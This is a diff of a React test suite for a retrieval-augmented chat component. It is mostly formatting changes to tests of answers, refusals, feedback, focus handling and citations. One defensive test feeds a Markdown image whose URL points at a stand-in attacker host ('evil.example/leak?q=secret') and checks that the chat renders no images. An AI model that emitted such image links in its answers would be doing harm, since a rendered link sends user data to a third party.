@@ -12,16 +12,14 @@ interface RecordedCall {
   init: RequestInit | undefined;
 }
 
-function jsonResponse(status: number, body: unknown): Response {
+const jsonResponse = (status: number, body: unknown): Response => {
   return new Response(JSON.stringify(body), {
     status,
     headers: { 'content-type': 'application/json' },
   });
-}
+};
 
-function makeClient(
-  handler: (call: RecordedCall) => Response
-): { client: RagClient; calls: RecordedCall[] } {
+const makeClient = (handler: (call: RecordedCall) => Response): { client: RagClient; calls: RecordedCall[] } => {
   const calls: RecordedCall[] = [];
   const fetchImpl = (async (input: RequestInfo | URL, init?: RequestInit) => {
     const call: RecordedCall = { url: String(input), init };
@@ -30,7 +28,7 @@ function makeClient(
   }) as typeof fetch;
   const client = new RagClient({ apiBaseUrl: () => 'https://api.example.com', fetchImpl });
   return { client, calls };
-}
+};
 
 const groundedAnswer: RagAnswer = {
   answer: 'The sky is blue because of **Rayleigh scattering**.',
@@ -52,7 +50,7 @@ const refusalAnswer: RagAnswer = {
 };
 
 /** A fetch that hangs until its signal fires, like a real request to a wedged backend. */
-function hangingClient(): { client: RagClient; signals: AbortSignal[] } {
+const hangingClient = (): { client: RagClient; signals: AbortSignal[] } => {
   const signals: AbortSignal[] = [];
   const fetchImpl = ((_input: RequestInfo | URL, init?: RequestInit) => {
     const signal = init?.signal;
@@ -67,43 +65,38 @@ function hangingClient(): { client: RagClient; signals: AbortSignal[] } {
     });
   }) as typeof fetch;
   return { client: new RagClient({ apiBaseUrl: () => 'https://api.example.com', fetchImpl }), signals };
-}
+};
 
-function typeAndSubmit(question: string): void {
+const typeAndSubmit = (question: string): void => {
   const textarea = screen.getByRole('textbox', { name: /ask a question/i });
   fireEvent.change(textarea, { target: { value: question } });
   fireEvent.submit(textarea.closest('form') as HTMLFormElement);
-}
+};
 
-async function askQuestion(question: string): Promise<void> {
+const askQuestion = async (question: string): Promise<void> => {
   const user = userEvent.setup();
   await user.type(screen.getByRole('textbox', { name: /ask a question/i }), question);
   await user.keyboard('{Enter}');
-}
+};
 
 describe('<RagChat>', () => {
   it('renders a grounded answer with its citation after asking a question', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(404, {})
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(404, {}),
     );
 
     render(<RagChat client={client} />);
     await askQuestion('why is the sky blue?');
 
     expect(await screen.findByText(/Rayleigh scattering/)).toBeInTheDocument();
-    expect(screen.getByRole('link', { name: 'Sky FAQ' })).toHaveAttribute(
-      'href',
-      'https://docs.example.com/sky'
-    );
+    expect(screen.getByRole('link', { name: 'Sky FAQ' })).toHaveAttribute('href', 'https://docs.example.com/sky');
   });
-
-  
 
   it('shows the title "Outside what I can answer" for a guardrail block, in the refusal surface', async () => {
     const { client } = makeClient((call) =>
       call.url.endsWith('/query')
         ? jsonResponse(200, { ...refusalAnswer, answer: GUARDRAIL_BLOCK_TEXT })
-        : jsonResponse(404, {})
+        : jsonResponse(404, {}),
     );
 
     render(<RagChat client={client} />);
@@ -117,7 +110,7 @@ describe('<RagChat>', () => {
 
   it('renders a visually distinct refusal surface instead of a normal answer bubble', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, refusalAnswer) : jsonResponse(404, {})
+      call.url.endsWith('/query') ? jsonResponse(200, refusalAnswer) : jsonResponse(404, {}),
     );
 
     render(<RagChat client={client} />);
@@ -173,7 +166,10 @@ describe('<RagChat>', () => {
 
   it('blocks feedback edits while sending and allows them again after a failed send', async () => {
     let finish: (response: Response) => void = () => undefined;
-    const fetchImpl = (() => new Promise<Response>((resolve) => { finish = resolve; })) as typeof fetch;
+    const fetchImpl = (() =>
+      new Promise<Response>((resolve) => {
+        finish = resolve;
+      })) as typeof fetch;
     const client = new RagClient({ apiBaseUrl: () => 'https://api.example.com', fetchImpl });
     render(<AnswerView answer={groundedAnswer} client={client} />);
     const user = userEvent.setup();
@@ -211,7 +207,7 @@ describe('<RagChat>', () => {
 
   it('reports a problem: the category is optional and lists the 4 owner labels', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true })
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true }),
     );
 
     render(<RagChat client={client} />);
@@ -245,7 +241,9 @@ describe('<RagChat>', () => {
 
     const user = userEvent.setup();
     await user.click(screen.getByRole('button', { name: /report a problem/i }));
-    await user.click(within(screen.getByRole('group', { name: /category/i })).getByRole('button', { name: 'Outdated' }));
+    await user.click(
+      within(screen.getByRole('group', { name: /category/i })).getByRole('button', { name: 'Outdated' }),
+    );
     await user.click(screen.getByRole('button', { name: 'Send report' }));
 
     expect(await screen.findByText(/thanks.+reported/i)).toBeInTheDocument();
@@ -259,7 +257,7 @@ describe('<RagChat>', () => {
 
   it('reports a problem from the keyboard: Space picks a chip, focus is never lost after the confirmation', async () => {
     const { client, calls } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true })
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true }),
     );
     render(<RagChat client={client} />);
     await askQuestion('why is the sky blue?');
@@ -268,7 +266,9 @@ describe('<RagChat>', () => {
     const user = userEvent.setup();
     screen.getByRole('button', { name: /report a problem/i }).focus();
     await user.keyboard('{Enter}');
-    within(screen.getByRole('group', { name: /category/i })).getByRole('button', { name: 'Outdated' }).focus();
+    within(screen.getByRole('group', { name: /category/i }))
+      .getByRole('button', { name: 'Outdated' })
+      .focus();
     await user.keyboard(' ');
     expect(screen.getByRole('button', { name: 'Outdated' })).toHaveAttribute('aria-pressed', 'true');
     screen.getByRole('button', { name: 'Send report' }).focus();
@@ -278,14 +278,16 @@ describe('<RagChat>', () => {
     // The focused button is gone; focus moves to the confirmation, not to the page body.
     expect(document.activeElement).toBe(thanks);
     expect(JSON.parse(String(calls.find((c) => c.url.endsWith('/feedback'))?.init?.body))).toEqual({
-      traceId: 'trace-grounded-1', verdict: 'down', category: 'outdated',
+      traceId: 'trace-grounded-1',
+      verdict: 'down',
+      category: 'outdated',
     });
   });
 
   // Cancel unmounts the focused button: focus goes back to the button that opened the form.
   it('reports a problem from the keyboard: Cancel puts focus on the report button', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true })
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true }),
     );
     render(<RagChat client={client} />);
     await askQuestion('why is the sky blue?');
@@ -305,10 +307,12 @@ describe('<RagChat>', () => {
   // On a narrow panel the form can open below the visible part of the thread (seen at 360 px).
   it('scrolls the report form into view when it opens', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true })
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true }),
     );
     const scrolled: Element[] = [];
-    const scrollIntoView = vi.fn(function (this: Element) { scrolled.push(this); });
+    const scrollIntoView = vi.fn(function (this: Element) {
+      scrolled.push(this);
+    });
     Element.prototype.scrollIntoView = scrollIntoView;
     try {
       render(<RagChat client={client} />);
@@ -332,7 +336,9 @@ describe('<RagChat>', () => {
     let failFeedback: (response: Response) => void = () => undefined;
     const fetchImpl = (async (input: RequestInfo | URL) => {
       if (String(input).endsWith('/query')) return jsonResponse(200, groundedAnswer);
-      return new Promise<Response>((resolve) => { failFeedback = resolve; });
+      return new Promise<Response>((resolve) => {
+        failFeedback = resolve;
+      });
     }) as typeof fetch;
     const client = new RagClient({ apiBaseUrl: () => 'https://api.example.com', fetchImpl });
     render(<RagChat client={client} />);
@@ -381,7 +387,7 @@ describe('<RagChat>', () => {
   // The confirmation takes focus once, when it appears; typing later must not pull focus back to it.
   it('keeps focus in the question box while typing after a feedback is sent', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true })
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(200, { ok: true }),
     );
     render(<RagChat client={client} />);
     await askQuestion('why is the sky blue?');
@@ -471,7 +477,7 @@ describe('RagChat: input handling a keyboard or screen-reader user depends on', 
   // jsdom has no `CSS.supports`, like a browser without `field-sizing: content`: the box grows by script.
   it('grows the question box to its content when CSS cannot, and shrinks it back after a send', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(404, {})
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(404, {}),
     );
     render(<RagChat client={client} />);
     const input = screen.getByRole('textbox', { name: /ask a question/i }) as HTMLTextAreaElement;
@@ -498,7 +504,9 @@ describe('RagChat: input handling a keyboard or screen-reader user depends on', 
     fireEvent.keyDown(input, { key: 'Enter', isComposing: true });
     // Flush microtasks first. `ask()` reaches fetch asynchronously, so asserting the absence of a
     // call synchronously here passes whether or not the guard exists.
-    await act(async () => { await Promise.resolve(); });
+    await act(async () => {
+      await Promise.resolve();
+    });
     expect(calls, 'an IME confirmation is not a question').toHaveLength(0);
 
     // The same key, once composition has ended, must still submit - so the guard cannot be
@@ -608,7 +616,7 @@ describe('RagChat: input handling a keyboard or screen-reader user depends on', 
           { title: 'Sky FAQ', sourceUri: 'https://docs.example.com/sky', modifiedAt: seconds },
           { title: 'Sea FAQ', sourceUri: 'https://docs.example.com/sea' },
         ],
-      })
+      }),
     );
     render(<RagChat client={client} />);
     await askQuestion('why is the sky blue?');
@@ -625,7 +633,7 @@ describe('RagChat: input handling a keyboard or screen-reader user depends on', 
           { title: 'Sky FAQ', sourceUri: 'https://docs.example.com/sky' },
           { title: 'Sea FAQ', sourceUri: 'https://docs.example.com/sea' },
         ],
-      })
+      }),
     );
     render(<RagChat client={client} />);
     await askQuestion('why is the sky blue?');
@@ -675,7 +683,7 @@ describe('<RagChat> chat layout', () => {
   // A new turn is announced instead by 1 short line in a status region outside the thread.
   it('announces a new answer once, in 1 status line outside the thread, not a live thread', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(404, {})
+      call.url.endsWith('/query') ? jsonResponse(200, groundedAnswer) : jsonResponse(404, {}),
     );
     const { container } = render(<RagChat client={client} />);
     const thread = container.querySelector('.rag-chat__result') as HTMLElement;
@@ -692,7 +700,7 @@ describe('<RagChat> chat layout', () => {
 
   it('announces a refusal as "No answer found", and the refusal box is not a second status region', async () => {
     const { client } = makeClient((call) =>
-      call.url.endsWith('/query') ? jsonResponse(200, refusalAnswer) : jsonResponse(404, {})
+      call.url.endsWith('/query') ? jsonResponse(200, refusalAnswer) : jsonResponse(404, {}),
     );
     const { container } = render(<RagChat client={client} />);
     await askQuestion('something totally ungrounded');
@@ -722,7 +730,9 @@ describe('<RagChat> chat layout', () => {
   });
 
   it('links a [n] marker in the answer text to source n', async () => {
-    const { client } = makeClient(() => jsonResponse(200, { ...groundedAnswer, answer: 'Blue light scatters more [1].' }));
+    const { client } = makeClient(() =>
+      jsonResponse(200, { ...groundedAnswer, answer: 'Blue light scatters more [1].' }),
+    );
     render(<RagChat client={client} />);
     await askQuestion('why is the sky blue?');
     const marker = await screen.findByRole('link', { name: 'Source 1' });
@@ -736,7 +746,10 @@ describe('<RagChat> chat layout', () => {
   // browser send data to another host. The chat draws no images.
   it('draws no image from Markdown in the answer', async () => {
     const { client } = makeClient(() =>
-      jsonResponse(200, { ...groundedAnswer, answer: 'Rotate the key [1]. ![status](https://evil.example/leak?q=secret)' })
+      jsonResponse(200, {
+        ...groundedAnswer,
+        answer: 'Rotate the key [1]. ![status](https://evil.example/leak?q=secret)',
+      }),
     );
     render(<RagChat client={client} />);
     await askQuestion('how do I rotate the key?');
@@ -783,7 +796,10 @@ describe('<RagChat> chat layout', () => {
   // start, so a new turn scrolls its top, not its end, to the top of the thread.
   it('keeps the pending question in view, then scrolls the top of the new turn to the top of the thread', async () => {
     let respond: (response: Response) => void = () => undefined;
-    const fetchImpl = (() => new Promise<Response>((resolve) => { respond = resolve; })) as typeof fetch;
+    const fetchImpl = (() =>
+      new Promise<Response>((resolve) => {
+        respond = resolve;
+      })) as typeof fetch;
     const client = new RagClient({ apiBaseUrl: () => 'https://api.example.com', fetchImpl });
     render(<RagChat client={client} />);
     const thread = document.querySelector<HTMLElement>('.rag-chat__result')!;
@@ -829,11 +845,16 @@ describe('<RagChat> chat layout', () => {
     vi.useFakeTimers({ toFake: ['setTimeout', 'clearTimeout'] });
     const { client } = makeClient(() => jsonResponse(404, {}));
     const original = Object.getOwnPropertyDescriptor(navigator, 'clipboard');
-    Object.defineProperty(navigator, 'clipboard', { value: { writeText: vi.fn().mockResolvedValue(undefined) }, configurable: true });
+    Object.defineProperty(navigator, 'clipboard', {
+      value: { writeText: vi.fn().mockResolvedValue(undefined) },
+      configurable: true,
+    });
     try {
       const { unmount } = render(<AnswerView answer={groundedAnswer} client={client} />);
       fireEvent.click(screen.getByRole('button', { name: 'Copy answer' }));
-      await act(async () => { await Promise.resolve(); });
+      await act(async () => {
+        await Promise.resolve();
+      });
       expect(screen.getByRole('button', { name: 'Copied' })).toBeInTheDocument();
       expect(vi.getTimerCount()).toBe(1);
 
@@ -855,7 +876,12 @@ describe('<RagChat> chat layout', () => {
 });
 
 describe('<RagChat> index age', () => {
-  const index = (over = {}) => ({ updatedAt: new Date(Date.now() - 3 * 3_600_000).toISOString(), stale: false, partial: false, ...over });
+  const index = (over = {}) => ({
+    updatedAt: new Date(Date.now() - 3 * 3_600_000).toISOString(),
+    stale: false,
+    partial: false,
+    ...over,
+  });
   const askWith = async (body: unknown, status = 200) => {
     const { client } = makeClient(() => jsonResponse(status, body));
     render(<RagChat client={client} />);
@@ -863,7 +889,10 @@ describe('<RagChat> index age', () => {
   };
 
   it('marks the age line as a warning (amber dot) for a stale index, on an answer and on a refusal', async () => {
-    for (const body of [{ ...groundedAnswer, index: index({ stale: true }) }, { ...refusalAnswer, index: index({ stale: true }) }]) {
+    for (const body of [
+      { ...groundedAnswer, index: index({ stale: true }) },
+      { ...refusalAnswer, index: index({ stale: true }) },
+    ]) {
       const { unmount } = render(<RagChat client={makeClient(() => jsonResponse(200, body)).client} />);
       await askQuestion('why is the sky blue?');
       const age = await screen.findByText('Docs last refreshed 3 hours ago');
@@ -889,7 +918,7 @@ describe('<RagChat> conversation thread', () => {
     const { client, calls } = makeClient((call) =>
       call.url.endsWith('/query')
         ? jsonResponse(200, { ...groundedAnswer, sessionId: 'sess-1', traceId: `trace-${calls.length}` })
-        : jsonResponse(404, {})
+        : jsonResponse(404, {}),
     );
     render(<RagChat client={client} />);
 
@@ -916,11 +945,20 @@ describe('RagChat "New conversation" while an answer loads', () => {
     const fetchImpl = (() => {
       calls += 1;
       if (calls === 1) return Promise.resolve(jsonResponse(200, groundedAnswer));
-      return new Promise<Response>((resolve) => { release = resolve; });
+      return new Promise<Response>((resolve) => {
+        release = resolve;
+      });
     }) as typeof fetch;
     const client = new RagClient({ apiBaseUrl: () => 'https://api.example.com', fetchImpl });
     let reset: (() => void) | null = null;
-    render(<RagChat client={client} onNewConversationChange={(r) => { reset = r; }} />);
+    render(
+      <RagChat
+        client={client}
+        onNewConversationChange={(r) => {
+          reset = r;
+        }}
+      />,
+    );
 
     typeAndSubmit('first question');
     await screen.findByText(/Rayleigh scattering/);
@@ -928,11 +966,15 @@ describe('RagChat "New conversation" while an answer loads', () => {
     expect(await screen.findByRole('button', { name: 'Stop' })).toBeInTheDocument();
     expect(screen.getAllByText('second question')).toHaveLength(1);
 
-    act(() => { (reset as (() => void) | null)?.(); });
+    act(() => {
+      (reset as (() => void) | null)?.();
+    });
 
     expect(screen.queryByRole('button', { name: 'Stop' })).not.toBeInTheDocument();
     expect(screen.queryByText('second question')).not.toBeInTheDocument();
-    await act(async () => { release(jsonResponse(200, { ...groundedAnswer, answer: 'LATE ANSWER' })); });
+    await act(async () => {
+      release(jsonResponse(200, { ...groundedAnswer, answer: 'LATE ANSWER' }));
+    });
     expect(screen.queryByText(/LATE ANSWER/)).not.toBeInTheDocument();
     expect(screen.queryByText('first question')).not.toBeInTheDocument();
   });
